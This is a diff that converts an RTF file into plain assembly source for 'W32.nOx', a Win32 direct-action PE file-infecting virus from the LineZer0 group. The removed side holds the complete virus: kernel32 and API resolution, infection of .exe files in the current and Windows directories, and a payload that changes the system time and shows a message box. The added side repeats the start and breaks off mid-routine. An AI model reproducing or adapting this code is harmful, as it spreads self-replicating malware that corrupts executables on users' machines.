@@ -1,621 +1,617 @@
-{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
-{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
-\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par ;
-\par ; W32.nOx
-\par ; written by f0re [lz0]
-\par ; -------------------------------------------------------------------------- ;
-\par ;
-\par ; Very special thanks to: SPo0ky and BlackJack.
-\par ; Also lots of thanks to: Darkman, Prizzy, Benny and T-2000.
-\par ;
-\par ; This is my first win32 virus :) It is a direct action PE infector.
-\par ; It adds the virus code to the target file by increasing the size
-\par ; of the file's last section. The virus is non-resident (heh.. im not
-\par ; that far with win32asm yet ;) and is not polymorphic.
-\par ;
-\par ; This virus is called win32.nOx. Nox means night, which refers to
-\par ; the payload of my virus. When the system time is between 24:** 
-\par ; hours and 7:** hours the virus changes the system time into 23:**.
-\par ; When an infected file is executed when the system time is equal to
-\par ; 03:** then a msg box pops up and again the time is set to 23:**; 
-\par ;
-\par ; **********************  Computers know nOx, not night ******************** ;\tab 
-\par 
-\par 
-\par .386
-\par .model flat, stdcall
-\par 
-\par locals
-\par jumps
-\par     extrn ExitProcess:PROC
-\par  
-\par .data
-\par     Start:
-\par \tab call GetDeltaHandle
-\par 
-\par     GetDeltaHandle:
-\par \tab pop ebp
-\par \tab sub ebp, offset GetDeltaHandle
-\par 
-\par \tab mov eax, dword ptr [ebp + offset oldip]\tab \tab ; restore old ip
-\par \tab add eax, dword ptr [ebp + offset imagebase]\tab ; and imagbase
-\par         push eax\tab \tab \tab \tab \tab ; save on stack
-\par 
-\par \tab pushad
-\par         mov esi, [esp + 24h]               \tab \tab     \tab   \tab 
-\par \tab call GET_KERNEL32\tab \tab \tab \tab ; find kernelbase
-\par \tab or esi, esi\tab \tab \tab \tab \tab 
-\par \tab jz GetOut\tab \tab \tab \tab \tab 
-\par \tab call GET_API_ADDRESSES\tab \tab \tab \tab ; find getprocaddress
-\par \tab call CHOOSE_DIR\tab \tab \tab \tab \tab ; infect targets
-\par \tab call MSGBOX\tab \tab \tab \tab \tab ; possible payload
-\par \tab popad
-\par 
-\par     GetOut:
-\par         ret\tab \tab \tab \tab \tab \tab ; return to host
-\par 
-\par ;****************************************************************************;
-\par ;(PROC)==================[ get kernel32.dll address ]========================;
-\par ;****************************************************************************;
-\par 
-\par GET_KERNEL32 proc near
-\par \tab \tab \tab \tab 
-\par     SetSEH:
-\par \tab pushad\tab \tab \tab \tab \tab \tab 
-\par \tab push offset ErrorHandler\tab \tab \tab ; set new SEH handler
-\par \tab push dword ptr fs:[0]\tab \tab \tab \tab ; save old SEH handler
-\par \tab mov dword ptr fs:[0], esp\tab \tab \tab ; initiate SEH frame
-\par 
-\par     KernelLoop:
-\par \tab cmp dword ptr [esi + 0b4h], esi\tab \tab \tab ; find imagebase of\tab 
-\par \tab je FoundKernel\tab \tab \tab \tab \tab ; kernel (80d + 34h)
-\par \tab dec esi
-\par \tab jmp KernelLoop
-\par 
-\par     ErrorHandler:
-\par \tab mov esp, [esp + 8]\tab \tab \tab \tab ; if we arrive here
-\par \tab xor esi, esi\tab \tab \tab \tab \tab ; something went wrong
-\par \tab jmp RestoreSEH\tab \tab \tab \tab \tab 
-\par 
-\par     FoundKernel:
-\par \tab mov dword ptr [ebp + kernel32address], esi\tab ; found the kernelbase
-\par 
-\par     RestoreSEH:
-\par \tab pop dword ptr fs:[0]\tab \tab \tab \tab ; restore old SEH\tab \tab 
-\par \tab add esp, 4\tab \tab \tab \tab \tab ; handler
-\par \tab popad\tab \tab \tab \tab \tab \tab 
-\par \tab ret\tab \tab \tab \tab \tab \tab 
-\par  
-\par GET_KERNEL32 endp
-\par 
-\par ;****************************************************************************;
-\par ;(PROC)==============[ load GetProcAddress api address ]=====================;
-\par ;****************************************************************************;
-\par 
-\par GET_API_ADDRESSES proc near
-\par \tab \tab 
-\par     LoadExportTableData:
-\par     \tab mov edi, [ebp + offset kernel32address]\tab \tab ; get exporttable
-\par \tab add edi, [edi + 3ch]\tab \tab \tab \tab ; address from
-\par     \tab mov esi, [edi+78h]\tab \tab \tab \tab ; kernel's PE header
-\par \tab add esi, [ebp + offset kernel32address]\tab \tab 
-\par    
-\par \tab mov eax, dword ptr [esi+18h]\tab \tab \tab 
-\par \tab mov [ebp+offset numberofnames], eax\tab \tab ; save number of names
-\par \tab \tab 
-\par \tab mov eax, dword ptr [esi+1Ch]\tab \tab \tab ; get ra of table with 
-\par     \tab add eax, [ebp+offset kernel32address]\tab \tab ; pointers to funtion
-\par     \tab mov [ebp+addressoffunctions], eax\tab \tab ; addresses
-\par 
-\par \tab mov eax, dword ptr [esi+20h]\tab \tab \tab ; get ra of table with
-\par     \tab add eax, [ebp+offset kernel32address]\tab \tab ; pointers to names
-\par     \tab mov [ebp+addressofnames],  eax\tab \tab \tab ; of functions
-\par \tab 
-\par \tab mov eax, dword ptr [esi+24h]\tab \tab \tab ; get ra of table with
-\par \tab add eax, [ebp+offset kernel32address]\tab \tab ; pointers to ordinals
-\par \tab mov [ebp+addressofordinals], eax\tab \tab ; of functions
-\par 
-\par     BeginProcAddressSearch:
-\par     \tab mov esi, [ebp+offset addressofnames]\tab \tab ; search for GetProc
-\par     \tab mov [ebp+offset AONindex], esi\tab \tab \tab ; Address API in names
-\par     \tab mov edi, [esi]\tab \tab \tab \tab \tab ; table
-\par     \tab add edi, [ebp+offset kernel32address]\tab \tab 
-\par     \tab mov ecx, 0\tab \tab \tab \tab \tab 
-\par     \tab lea ebx, [ebp + offset AGetProcAddress]\tab \tab 
-\par 
-\par     TryAgain:
-\par     \tab mov esi, ebx\tab \tab \tab \tab \tab 
-\par 
-\par     MatchByte:
-\par     \tab cmpsb
-\par     \tab jne NextOne\tab \tab \tab \tab \tab 
-\par     \tab cmp byte ptr [esi], 0\tab \tab \tab \tab ; did the entire string
-\par     \tab je GotIt\tab \tab \tab \tab \tab ; match ?
-\par     \tab jmp MatchByte
-\par 
-\par     NextOne:
-\par     \tab inc cx\tab \tab \tab \tab \tab \tab 
-\par     \tab add dword ptr [ebp+offset AONindex], 4\tab \tab ; get next namepointer
-\par     \tab mov esi, [ebp+offset AONindex]\tab \tab \tab ; in table (4 dwords)
-\par     \tab mov edi, [esi]\tab \tab \tab \tab \tab 
-\par     \tab add edi, [ebp+offset kernel32address]\tab \tab ; align with kernelbase
-\par     \tab jmp TryAgain
-\par 
-\par     GotIt:
-\par     \tab shl ecx, 1\tab \tab \tab \tab \tab 
-\par     \tab mov esi, [ebp+offset addressofordinals]\tab \tab ; ordinal = nameindex *
-\par     \tab add esi, ecx\tab \tab \tab \tab \tab ; size of ordinal entry
-\par     \tab xor eax, eax\tab \tab \tab \tab \tab ; + ordinal table base
-\par     \tab mov ax, word ptr [esi]\tab \tab \tab \tab 
-\par     \tab shl eax, 2\tab \tab \tab \tab \tab ; address of function =
-\par     \tab mov esi, [ebp+offset addressoffunctions]\tab ; ordinal * size of
-\par     \tab add esi, eax\tab \tab \tab \tab \tab ; entry of address 
-\par     \tab mov edi, dword ptr [esi]\tab \tab \tab ; table + base of 
-\par     \tab add edi, [ebp+ offset kernel32address]\tab \tab ; addresstable
-\par     \tab mov [ebp+offset AGetProcAddressA], edi\tab \tab ; save GPA address
-\par 
-\par     GetUser32Base:
-\par \tab lea eax, [ebp + offset user32]\tab \tab \tab ; get user32.dll
-\par \tab push eax\tab \tab \tab \tab \tab ; base address
-\par \tab lea eax, [ebp + offset AGetModuleHandle]\tab ; with GMH api
-\par \tab call GETAPI
-\par \tab or eax, eax\tab \tab \tab \tab \tab 
-\par \tab jnz GetMessageBoxApi\tab \tab \tab \tab 
-\par 
-\par     LoadLibrary:
-\par \tab lea eax, [ebp + offset user32]\tab \tab \tab ; not found, then
-\par \tab push eax\tab \tab \tab \tab \tab ; load the dll
-\par \tab lea eax, [ebp + offset ALoadLibrary]\tab \tab ; first
-\par \tab call GETAPI\tab \tab \tab \tab \tab ; try to get the 
-\par \tab jmp GetUser32Base\tab \tab \tab \tab ; base again
-\par 
-\par     GetMessageBoxApi:
-\par \tab lea ebx, [ebp + offset AMessageBox]\tab \tab ; find address of
-\par \tab push ebx\tab \tab \tab \tab \tab ; MessageBox api
-\par \tab push eax
-\par \tab call [ebp + offset AGetProcAddressA]\tab \tab 
-\par \tab mov [ebp + offset AMessageBoxA], eax\tab \tab ; and save it
-\par \tab ret\tab 
-\par   
-\par GET_API_ADDRESSES endp
-\par 
-\par ;****************************************************************************;
-\par ;(PROC)=======================[ get api address ]============================;
-\par ;****************************************************************************;
-\par 
-\par GETAPI proc near
-\par 
-\par \tab push eax\tab \tab \tab \tab \tab 
-\par \tab push dword ptr [ebp+ offset kernel32address]\tab ; load kernelbase
-\par \tab call [ebp + offset AGetProcAddressA]\tab \tab ; and get api address
-\par \tab jmp eax\tab \tab \tab \tab \tab \tab ; call the api
-\par \tab ret\tab \tab \tab \tab \tab \tab ; return
-\par \tab  
-\par GETAPI endp
-\par 
-\par ;****************************************************************************;
-\par ;(PROC)==========================[ choose dir ]==============================;
-\par ;****************************************************************************;
-\par 
-\par CHOOSE_DIR proc near
-\par 
-\par     InfectCurrentDir:
-\par \tab call FIND_FILE\tab \tab \tab \tab \tab ; infect current dir
-\par 
-\par     GetWindowsDir:
-\par \tab push 128h\tab \tab \tab \tab \tab ; size of dirstring\tab \tab 
-\par \tab lea eax, [ebp + offset windir]\tab \tab \tab ; save it here
-\par \tab push eax
-\par \tab lea eax, [ebp + offset AGetWindowsDirectory]\tab ; get windows dir
-\par \tab call GETAPI
-\par 
-\par     SetWindowsDir:\tab 
-\par \tab lea eax, [ebp + offset windir]\tab \tab \tab ; change to windir
-\par \tab push eax
-\par \tab lea eax, [ebp + offset ASetCurrentDirectory]\tab 
-\par \tab call GETAPI
-\par \tab call FIND_FILE\tab \tab \tab \tab \tab ; infect windir
-\par \tab ret
-\par 
-\par CHOOSE_DIR endp
-\par 
-\par ;****************************************************************************;
-\par ;(PROC)=========================[ find file ]================================;
-\par ;****************************************************************************;
-\par 
-\par FIND_FILE proc near
-\par \tab \tab 
-\par     SearchFile:
-\par \tab mov byte ptr [ebp+offset infectionnumber], 4    ; infect 4 files
-\par \tab mov byte ptr [ebp+ offset infectionflag], 0    \tab ; zero out infectflag\tab 
-\par \tab lea edi, [ebp + offset win32finddata]\tab \tab ; point to win32find
-\par \tab lea eax, [ebp + offset win32finddata]\tab \tab ; data string
-\par \tab push eax
-\par \tab lea eax, [ebp + offset exestring]\tab \tab ; look for .exe files
-\par \tab push eax
-\par \tab lea eax, [ebp + offset AFindFirstFile]\tab \tab ; find the first file
-\par \tab call GETAPI
-\par 
-\par \tab inc eax\tab \tab \tab \tab \tab \tab ; if no file is found
-\par         jz EndSearch                                   \tab ; eax = 0fffffffh
-\par \tab dec eax\tab \tab \tab \tab \tab \tab ; else eax = file 
-\par \tab push eax\tab \tab \tab \tab \tab ; handle
-\par \tab jmp GoInfectIt
-\par 
-\par     FindAnotherFile:
-\par \tab pop eax
-\par \tab push eax
-\par \tab lea edi, [ebp + offset win32finddata] 
-\par \tab push edi
-\par \tab push eax
-\par \tab lea eax, [ebp + offset AFindNextFile]\tab \tab ; find another file
-\par \tab call GETAPI
-\par \tab cmp eax, 0
-\par \tab je AllDone
-\par 
-\par     GoInfectIt:
-\par \tab mov ecx, dword ptr [ebp + win32finddata + 20h]\tab ; ecx = filesize
-\par \tab mov [ebp + offset filesize], ecx\tab \tab ; save the filesize
-\par \tab add ecx, Leap - Start + 1000h\tab \tab \tab ; filesize + virus
-\par \tab mov [ebp + offset memory], ecx\tab \tab \tab ; +workspace=memory
-\par 
-\par \tab call INFECT_FILE
-\par 
-\par     InfectionSucceeded:
-\par \tab cmp byte ptr [ebp + offset infectionflag], 1\tab ; file infected ?
-\par \tab jne InfectNextOne\tab 
-\par \tab dec byte ptr [ebp+offset infectionnumber]\tab ; one less to go
-\par \tab mov byte ptr [ebp+ offset infectionflag], 0\tab ; reset flag
-\par 
-\par     InfectNextOne:
-\par \tab cmp byte ptr [ebp+offset infectionnumber], 0\tab ; infected enough?
-\par \tab jne FindAnotherFile
-\par 
-\par     AllDone:
-\par \tab pop eax
-\par 
-\par     EndSearch:
-\par \tab ret
-\par 
-\par FIND_FILE endp
-\par 
-\par ;****************************************************************************;
-\par ;(PROC)========================[ infect file ]===============================;
-\par ;****************************************************************************;
-\par 
-\par INFECT_FILE proc near
-\par 
-\par      SetAttributesToNormal:
-\par \tab push 80h\tab 
-\par \tab lea esi, dword ptr [ebp + win32finddata + 2ch]\tab ; esi = filename\tab \tab \tab \tab 
-\par \tab push esi\tab \tab \tab \tab \tab 
-\par \tab lea eax, [ebp + offset ASetFileAttributes]\tab 
-\par \tab call GETAPI
-\par \tab 
-\par      OpenFile:
-\par \tab push 0\tab \tab \tab \tab \tab \tab ; template handle=0
-\par \tab push 20h\tab \tab \tab \tab \tab ; attributes=any file
-\par \tab push 3\tab \tab \tab \tab \tab \tab ; type= existing file
-\par \tab push 0\tab \tab \tab \tab \tab \tab ; security option = 0
-\par \tab push 1\tab \tab \tab \tab \tab \tab ; shared for read
-\par \tab push 80000000h or 40000000h\tab \tab \tab ; generic read write
-\par \tab push esi\tab \tab \tab \tab \tab ; offset file name
-\par \tab lea eax, [ebp+offset ACreateFile]
-\par \tab call GETAPI
-\par 
-\par \tab mov [ebp + offset filehandle], eax
-\par \tab cmp eax, -1
-\par \tab je InfectionError
-\par 
-\par ;-------------------------------[ map file ]---------------------------------;
-\par 
-\par     CreateFileMapping:\tab \tab \tab \tab \tab ; allocates the memory
-\par \tab push 0\tab \tab \tab \tab \tab \tab ; filename handle = 0
-\par \tab push dword ptr [ebp+ offset memory]\tab \tab ; max size = memory
-\par \tab push 0\tab \tab \tab \tab \tab \tab ; minumum size = 0
-\par \tab push 4\tab \tab \tab \tab \tab \tab ; read / write access
-\par \tab push 0\tab \tab \tab \tab \tab \tab ; sec. attrbs= default
-\par \tab push dword ptr [ebp + offset filehandle]
-\par \tab lea eax, [ebp + offset ACreateFileMapping]
-\par \tab call GETAPI\tab \tab \tab \tab \tab ; eax = new map handle
-\par 
-\par \tab mov [ebp + offset maphandle], eax
-\par \tab or eax, eax
-\par \tab jz CloseFile\tab \tab \tab \tab \tab 
-\par 
-\par     MapViewOfFile:
-\par \tab push dword ptr [ebp + offset memory]\tab \tab ; memory to map
-\par \tab push 0\tab \tab \tab \tab \tab \tab ; file offset
-\par \tab push 0\tab \tab \tab \tab \tab \tab ; file offset
-\par \tab push 2\tab \tab \tab \tab \tab \tab ; file map write mode
-\par \tab push eax\tab \tab \tab \tab \tab ; file map handle
-\par \tab lea eax, [ebp + offset AMapViewOfFile]\tab \tab ; ok map the file
-\par \tab call GETAPI
-\par 
-\par \tab or eax, eax
-\par \tab jz CloseMap
-\par \tab mov esi, eax\tab \tab \tab \tab \tab ; esi= base of map
-\par \tab mov [ebp + offset mapaddress], esi\tab \tab ; save that base
-\par 
-\par     DoSomeChecks:
-\par \tab cmp word ptr [esi], 'ZM'\tab \tab \tab ; an exe file?
-\par \tab jne UnmapView\tab 
-\par \tab cmp word ptr [esi + 38h], 'dd'\tab \tab \tab ; already infected?
-\par \tab je UnmapView
-\par 
-\par     OkGo:
-\par \tab mov ebx, dword ptr [esi + 3ch]\tab \tab \tab 
-\par \tab cmp ebx, 200h
-\par \tab ja UnmapView
-\par \tab add ebx, esi
-\par \tab cmp word ptr [ebx], 'EP'\tab \tab \tab ; is it a PE file ?
-\par \tab jne UnmapView
-\par \tab \tab 
-\par \tab mov [ebp + offset PEheader], ebx\tab \tab ; save ra PE header
-\par \tab mov esi, ebx
-\par \tab mov eax, [esi + 28h]
-\par \tab mov [ebp + offset oldip], eax\tab \tab \tab ; save old ip
-\par \tab mov eax, [esi + 34h]
-\par \tab mov [ebp + offset imagebase], eax\tab \tab ; save imagebase
-\par \tab 
-\par ;------------------------------[ append section ]----------------------------;
-\par 
-\par     LocateBeginOfLastSection:
-\par \tab mov ebx, [esi + 74h]\tab \tab \tab \tab ; no of dir entries\tab 
-\par \tab shl ebx, 3\tab \tab \tab \tab \tab ; * size of entries
-\par \tab xor eax, eax\tab \tab \tab \tab \tab 
-\par \tab mov ax, word ptr [esi + 6h]\tab \tab \tab ; no of sections
-\par \tab dec eax\tab \tab \tab \tab \tab \tab ; (we want the last-1
-\par \tab mov ecx, 28h\tab \tab \tab \tab \tab ; sectionheader)
-\par \tab mul ecx\tab \tab \tab \tab \tab \tab ; * header size
-\par \tab add esi, 78h\tab \tab \tab \tab \tab ; now esi points to
-\par \tab add esi, ebx\tab \tab \tab \tab \tab ; begin of last 
-\par \tab add esi, eax\tab \tab \tab \tab \tab ; section's header
-\par 
-\par     ChangeLastSectionHeader:
-\par \tab or dword ptr [esi + 24h], 00000020h or 20000000h or 80000000h 
-\par 
-\par     NewPhysicalSize:
-\par \tab mov eax, dword ptr [esi+10h]\tab \tab \tab ; old phys size
-\par \tab add eax, Leap-Start
-\par \tab mov dword ptr [esi+10h], eax  \tab \tab \tab ; save it
-\par 
-\par     VirtualSizeCheck:
-\par \tab mov edi, dword ptr [esi + 8h]\tab \tab \tab ; get old 
-\par \tab cmp eax, edi\tab \tab \tab \tab \tab ; virtualsize
-\par         jge NewVirtualSize
-\par 
-\par     VirtualSizeIsVirtual:
-\par \tab add edi, Leap-Start
-\par \tab mov eax, edi
-\par 
-\par     NewVirtualSize:
-\par \tab mov ecx, [ebp + offset PEheader]
-\par \tab mov ecx, [ecx + 38h]
-\par \tab div ecx\tab \tab \tab \tab \tab \tab ; and align it to
-\par \tab inc eax\tab \tab \tab \tab \tab \tab ; the sectionalign
-\par \tab mul ecx
-\par \tab mov [esi + 8h], eax\tab \tab \tab \tab ; save new value
-\par 
-\par     NewAlignedImageSize:
-\par \tab mov eax, dword ptr [esi + 0ch]\tab \tab \tab ; get virtual offset\tab 
-\par \tab add eax, dword ptr [esi + 8h]\tab \tab \tab ; + new virtual size
-\par \tab mov [ebp+ imagesize], eax\tab \tab \tab ; = new imagesize
-\par 
-\par     NewAlignedFileSize:
-\par \tab mov eax, dword ptr [esi+10h]\tab \tab \tab ; get new phys size
-\par \tab add eax, dword ptr [esi + 14h]\tab \tab \tab ; add offset of phys
-\par \tab mov [ebp + offset filesize], eax\tab \tab ; size = filesize
-\par 
-\par     CalculateNewIp:
-\par \tab mov eax, dword ptr [esi+10h]\tab \tab \tab ; new phys size\tab 
-\par \tab add eax, dword ptr [esi + 0ch]\tab \tab \tab ; + virtual offset
-\par \tab sub eax, Leap - Start\tab \tab \tab \tab ; - virussize
-\par \tab mov [ebp + newip], eax\tab \tab \tab \tab ; new ip
-\par 
-\par     CopyVirusToEndOfFile:
-\par \tab mov edi, dword ptr [esi+10h]\tab \tab \tab ; new phys size\tab 
-\par \tab sub edi, Leap-Start\tab 
-\par \tab add edi, [ebp + offset mapaddress]\tab \tab ; mapaddress
-\par \tab add edi, [esi + 14h]\tab \tab \tab \tab ; add raw data offset
-\par \tab lea esi, [ebp + Start]\tab \tab \tab \tab ; copy virus
-\par \tab mov ecx, (Leap-Start)/4 + 4
-\par \tab cld
-\par \tab rep movsd
-\par 
-\par     UpdatePEHeaderWithChanges:
-\par \tab mov esi, dword ptr [ebp + offset mapaddress]\tab 
-\par \tab mov word ptr [esi + 38h], 'dd'\tab \tab \tab ; set infectionmark
-\par \tab mov esi, dword ptr [ebp + offset PEheader]\tab 
-\par \tab mov eax, dword ptr [ebp + offset newip]\tab \tab 
-\par \tab mov [esi + 28h], eax\tab \tab \tab \tab ; set new ip
-\par \tab mov eax, [ebp + offset imagesize]\tab \tab 
-\par \tab mov [esi + 50h], eax\tab \tab \tab \tab ; set new imagesize
-\par 
-\par     SetInfectionFlag:
-\par \tab mov byte ptr [ebp + offset infectionflag], 1\tab ; set infectionflag
-\par 
-\par     UnmapView:
-\par \tab push dword ptr [ebp + offset mapaddress]
-\par \tab lea eax, [ebp + AUnmapViewOfFile]
-\par \tab call GETAPI
-\par 
-\par     CloseMap:
-\par \tab push dword ptr [ebp + offset maphandle]
-\par \tab lea eax, [ebp + ACloseHandle]
-\par \tab call GETAPI
-\par 
-\par   \tab push 0
-\par \tab push 0
-\par \tab push dword ptr [ebp + offset filesize]
-\par \tab push dword ptr [ebp + offset filehandle]
-\par \tab lea eax, [ebp + offset ASetFilePointer]
-\par \tab call GETAPI
-\par 
-\par \tab push dword ptr [ebp + offset filehandle]
-\par \tab lea eax, [ebp + offset ASetEndOfFile]
-\par \tab call GETAPI
-\par 
-\par ;--------------------------------[ close file ]------------------------------;
-\par 
-\par     CloseFile:
-\par \tab 
-\par \tab lea eax, [ebp + offset win32finddata + 14h]
-\par \tab push eax\tab 
-\par \tab lea eax, [ebp + offset win32finddata + 0ch]
-\par \tab push eax
-\par \tab lea eax, [ebp + offset win32finddata + 4h]
-\par \tab push eax
-\par \tab push dword ptr [ebp+ offset filehandle]
-\par \tab lea eax, [ebp + ASetFileTime]
-\par \tab call GETAPI
-\par 
-\par \tab push dword ptr [ebp+ offset filehandle]
-\par \tab lea eax, [ebp +offset ACloseHandle]
-\par \tab call GETAPI
-\par 
-\par     InfectionError:
-\par \tab push dword ptr [ebp + offset win32finddata]
-\par \tab lea eax, dword ptr [ebp + win32finddata + 2ch]\tab 
-\par \tab push eax
-\par \tab lea eax, [ebp + offset ASetFileAttributes]
-\par \tab call GETAPI
-\par \tab ret
-\par 
-\par INFECT_FILE endp
-\par 
-\par ;****************************************************************************;
-\par ;(PROC)===========================[ payload ]================================;
-\par ;****************************************************************************;
-\par 
-\par MSGBOX proc near
-\par 
-\par \tab lea eax, [ebp + offset yourtime]
-\par \tab push eax
-\par \tab lea eax, [ebp + offset AGetSystemTime]
-\par \tab call GETAPI
-\par 
-\par \tab cmp word ptr [ebp + offset yourtime.wHour], 23d
-\par \tab jb NextTimeCheck
-\par \tab jmp ChangeTime
-\par 
-\par     NextTimeCheck:
-\par \tab cmp word ptr [ebp + offset yourtime.wHour], 6d
-\par \tab jge SkipIt
-\par 
-\par     BoxCheck:
-\par \tab cmp word ptr [ebp + offset yourtime.wHour], 2d
-\par \tab je MsgBox
-\par 
-\par     ChangeTime:
-\par \tab mov word ptr [ebp + offset yourtime.wHour], 22d
-\par \tab lea eax, [ebp + offset yourtime]
-\par \tab push eax
-\par \tab lea eax, [ebp + offset ASetSystemTime]
-\par \tab call GETAPI\tab 
-\par \tab jmp SkipIt
-\par 
-\par     MsgBox:
-\par \tab push 1000h                             \tab 
-\par     \tab lea eax, [ebp +  offset windowtitle]\tab 
-\par \tab push eax
-\par     \tab lea eax, [ebp + offset string]
-\par \tab push eax
-\par     \tab push 0                                 \tab 
-\par     \tab call dword ptr [ebp + AMessageBoxA]   \tab 
-\par         jmp ChangeTime
-\par 
-\par     SkipIt:
-\par \tab ret
-\par 
-\par MSGBOX endp
-\par 
-\par ;****************************************************************************;
-\par ;(PROC)=============================[ data ]=================================;
-\par ;****************************************************************************;
-\par   
-\par     kernel32address dd 0
-\par 
-\par     user32 db "USER32.dll",0
-\par     numberofnames dd ?
-\par     addressoffunctions dd ?
-\par     addressofnames dd ?
-\par     addressofordinals dd ?
-\par     AONindex dd ?
-\par     AGetProcAddress db "GetProcAddress", 0\tab 
-\par     AGetProcAddressA dd 0\tab \tab \tab 
-\par     AMessageBox db "MessageBoxA",0
-\par     AMessageBoxA dd 0
-\par     AFindFirstFile db "FindFirstFileA",0
-\par     ACreateFile\tab db "CreateFileA",0
-\par     ASetCurrentDirectory db "SetCurrentDirectoryA",0
-\par     ASetFileAttributes db "SetFileAttributesA",0
-\par     ACreateFileMapping db "CreateFileMappingA",0
-\par     AMapViewOfFile db "MapViewOfFile",0
-\par     AUnmapViewOfFile db "UnmapViewOfFile",0
-\par     ACloseHandle db "CloseHandle",0
-\par     ASetFilePointer db "SetFilePointer",0
-\par     ASetEndOfFile db "SetEndOfFile",0
-\par     AGetModuleHandle db "GetModuleHandleA",0
-\par     ASetFileTime db "SetFileTime",0
-\par     ALoadLibrary db "LoadLibraryA",0
-\par     AFindNextFile db "FindNextFileA",0
-\par     AGetSystemTime db "GetSystemTime",0
-\par     ASetSystemTime db "SetSystemTime",0
-\par     AGetWindowsDirectory db "GetWindowsDirectoryA",0
-\par 
-\par     win32finddata db 104h dup(0)
-\par     exestring db "*.exe",0
-\par     windir db 104h dup(0)
-\par     infectionnumber db 4
-\par 
-\par     maphandle dd 0
-\par     mapaddress dd 0
-\par     memory dd 0
-\par     imagebase dd 0
-\par     imagesize dd 0
-\par     filealign dd 0
-\par     sectionalign dd 0
-\par     filehandle dd 0
-\par     filesize dd 0
-\par     PEheader dd 0
-\par     oldip dd offset ExitFirstGen
-\par     newip dd 0
-\par     infectionflag db 0
-\par 
-\par     virusname db "W32.nOx", 0
-\par     virusauthor db "f0re [lz0]", 0
-\par     virustheme db "Computers know nOx, not night.",0
-\par 
-\par     string db "Dont you think that it is time to go to bed ? ", 0
-\par     windowtitle db "W32.nOx by f0re [lz0]", 0
-\par 
-\par     SYSTEMTIME STRUC
-\par     \tab     wYear dw 0
-\par \tab     wMonth dw 0
-\par \tab     wDayOfWeek dw 0
-\par \tab     wDay dw 0
-\par \tab     wHour dw 0
-\par \tab     wMinute dw 0
-\par \tab     wSecond dw 0
-\par \tab     wMilliseconds dw 0
-\par     SYSTEMTIME ENDS
-\par 
-\par     yourtime SYSTEMTIME <>
-\par 
-\par ;****************************************************************************;
-\par 
-\par     Leap:
-\par 
-\par .code
-\par 
-\par     ExitFirstGen:
-\par \tab push 0
-\par         call ExitProcess
-\par 
-\par end Start
-\par end
-\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par }
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+;
+; W32.nOx
+; written by f0re [lz0]
+; -------------------------------------------------------------------------- ;
+;
+; Very special thanks to: SPo0ky and BlackJack.
+; Also lots of thanks to: Darkman, Prizzy, Benny and T-2000.
+;
+; This is my first win32 virus :) It is a direct action PE infector.
+; It adds the virus code to the target file by increasing the size
+; of the file's last section. The virus is non-resident (heh.. im not
+; that far with win32asm yet ;) and is not polymorphic.
+;
+; This virus is called win32.nOx. Nox means night, which refers to
+; the payload of my virus. When the system time is between 24:** 
+; hours and 7:** hours the virus changes the system time into 23:**.
+; When an infected file is executed when the system time is equal to
+; 03:** then a msg box pops up and again the time is set to 23:**; 
+;
+; **********************  Computers know nOx, not night ******************** ;	
+
+.386
+.model flat, stdcall
+
+locals
+jumps
+    extrn ExitProcess:PROC
+ 
+.data
+    Start:
+	call GetDeltaHandle
+
+    GetDeltaHandle:
+	pop ebp
+	sub ebp, offset GetDeltaHandle
+
+	mov eax, dword ptr [ebp + offset oldip]		; restore old ip
+	add eax, dword ptr [ebp + offset imagebase]	; and imagbase
+        push eax					; save on stack
+
+	pushad
+        mov esi, [esp + 24h]               		    	  	
+	call GET_KERNEL32				; find kernelbase
+	or esi, esi					
+	jz GetOut					
+	call GET_API_ADDRESSES				; find getprocaddress
+	call CHOOSE_DIR					; infect targets
+	call MSGBOX					; possible payload
+	popad
+
+    GetOut:
+        ret						; return to host
+
+;****************************************************************************;
+;(PROC)==================[ get kernel32.dll address ]========================;
+;****************************************************************************;
+
+GET_KERNEL32 proc near
+				
+    SetSEH:
+	pushad						
+	push offset ErrorHandler			; set new SEH handler
+	push dword ptr fs:[0]				; save old SEH handler
+	mov dword ptr fs:[0], esp			; initiate SEH frame
+
+    KernelLoop:
+	cmp dword ptr [esi + 0b4h], esi			; find imagebase of	
+	je FoundKernel					; kernel (80d + 34h)
+	dec esi
+	jmp KernelLoop
+
+    ErrorHandler:
+	mov esp, [esp + 8]				; if we arrive here
+	xor esi, esi					; something went wrong
+	jmp RestoreSEH					
+
+    FoundKernel:
+	mov dword ptr [ebp + kernel32address], esi	; found the kernelbase
+
+    RestoreSEH:
+	pop dword ptr fs:[0]				; restore old SEH		
+	add esp, 4					; handler
+	popad						
+	ret						
+ 
+GET_KERNEL32 endp
+
+;****************************************************************************;
+;(PROC)==============[ load GetProcAddress api address ]=====================;
+;****************************************************************************;
+
+GET_API_ADDRESSES proc near
+		
+    LoadExportTableData:
+    	mov edi, [ebp + offset kernel32address]		; get exporttable
+	add edi, [edi + 3ch]				; address from
+    	mov esi, [edi+78h]				; kernel's PE header
+	add esi, [ebp + offset kernel32address]		
+   
+	mov eax, dword ptr [esi+18h]			
+	mov [ebp+offset numberofnames], eax		; save number of names
+		
+	mov eax, dword ptr [esi+1Ch]			; get ra of table with 
+    	add eax, [ebp+offset kernel32address]		; pointers to funtion
+    	mov [ebp+addressoffunctions], eax		; addresses
+
+	mov eax, dword ptr [esi+20h]			; get ra of table with
+    	add eax, [ebp+offset kernel32address]		; pointers to names
+    	mov [ebp+addressofnames],  eax			; of functions
+	
+	mov eax, dword ptr [esi+24h]			; get ra of table with
+	add eax, [ebp+offset kernel32address]		; pointers to ordinals
+	mov [ebp+addressofordinals], eax		; of functions
+
+    BeginProcAddressSearch:
+    	mov esi, [ebp+offset addressofnames]		; search for GetProc
+    	mov [ebp+offset AONindex], esi			; Address API in names
+    	mov edi, [esi]					; table
+    	add edi, [ebp+offset kernel32address]		
+    	mov ecx, 0					
+    	lea ebx, [ebp + offset AGetProcAddress]		
+
+    TryAgain:
